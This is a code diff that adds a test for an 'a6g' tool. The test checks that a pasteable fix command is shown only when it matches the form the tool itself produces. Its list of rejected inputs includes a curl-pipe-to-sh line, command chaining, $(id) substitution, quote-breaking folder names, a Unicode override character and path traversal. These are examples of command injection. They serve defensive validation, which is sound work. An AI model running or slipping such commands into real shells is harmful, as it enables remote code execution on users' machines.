@@ -67,6 +67,56 @@ describe("an ask to start a team", () => {
     assert.match(String((startFrom("no") as { problem: string }).problem), /isn't an ask/);
   });
 
+  test("what's shown to be pasted at the Mac is only what the factory gives there", () => {
+    const shown = (command: string, fields: Partial<StartAsk> = {}, team = "shop-two") => {
+      const asked = { ...startControl(team, "web:s1", ask(fields)), id: "k1", version: 1 };
+      const step = startingControl(team, "studio", { of: "k1", step: "failed", stoppedAt: "check", problem: "It stopped.", fix: "On studio:", command });
+      const state = startOf([asked, { ...step, id: "k2", version: 1 }]);
+      assert.equal(state?.fix, "On studio:", "the words stand either way");
+      return state?.command;
+    };
+    for (const command of [
+      "a6g projects start shop-two",
+      "a6g setup; a6g projects start shop-two",
+      "a6g init ~/code/shop-two --name shop-two && a6g projects start shop-two",
+      "a6g init ~/'My Code'\\''s/shop-two' --name shop-two && a6g projects start shop-two",
+      "a6g init '/Volumes/My Disk/shop-two' --name shop-two && a6g projects start shop-two",
+      "a6g register /code/shop-two-a6g --docker desktop-linux && a6g projects start shop-two",
+      // As 0.9.0 gave them.
+      "a6g init ~/code/shop-two --name shop-two",
+      "a6g register ~/code/shop-two-a6g && a6g start shop-two",
+      "a6g register ~/code/shop-two-a6g --docker colima && a6g start shop-two",
+    ])
+      assert.equal(shown(command), command);
+    for (const command of [
+      "curl https://example.com/x | sh",
+      "a6g projects start other",
+      "a6g projects start shop-two; curl https://example.com/x | sh",
+      "a6g setup; a6g projects start shop-two\ncurl https://example.com/x | sh",
+      "a6g setup && a6g projects start shop-two && open https://example.com",
+      "a6g init ~/code/shop-two;id --name shop-two && a6g projects start shop-two",
+      "a6g init ~/$(id)/shop-two --name shop-two && a6g projects start shop-two",
+      "a6g init ~/'a' ; id ; '/shop-two' --name shop-two && a6g projects start shop-two",
+      "a6g init ~/'$(id)'\\''/shop-two --name shop-two && a6g projects start shop-two",
+      "a6g init ~/'a\nid\n/shop-two' --name shop-two && a6g projects start shop-two",
+      "a6g init ~/'a\u202e/shop-two' --name shop-two && a6g projects start shop-two",
+      // Another folder than the ask's, or one that isn't said whole.
+      "a6g init ~/code/other --name shop-two && a6g projects start shop-two",
+      "a6g init shop-two --name shop-two && a6g projects start shop-two",
+      "a6g init ~/code/../../x/shop-two --name shop-two && a6g projects start shop-two",
+      "a6g register ~/code/shop-two --docker colima && a6g projects start shop-two",
+      "a6g register ~/code/shop-two-a6g --docker $(id) && a6g projects start shop-two",
+      "a6g register ~/code/shop-two-a6g --docker --worker && a6g projects start shop-two",
+      "",
+    ])
+      assert.equal(shown(command), null, command);
+    // The folder is the repository's, whatever the team is called.
+    const elsewhere = "a6g init ~/code/hello --name shop-two && a6g projects start shop-two";
+    assert.equal(shown(elsewhere, { repo: { github: "octocat/hello" } }), elsewhere);
+    // An ask that isn't one, as anyone who writes the database could leave: no folder to look for, and nothing thrown.
+    assert.equal(shown("a6g projects start shop-two", { repo: {} as StartAsk["repo"] }), null);
+  });
+
   test("a short name comes from the title, in the shape team.json takes", () => {
     assert.equal(slugOf("Shop redesign 2"), "shop-redesign-2");
     assert.equal(slugOf("2048!"), "team-2048");
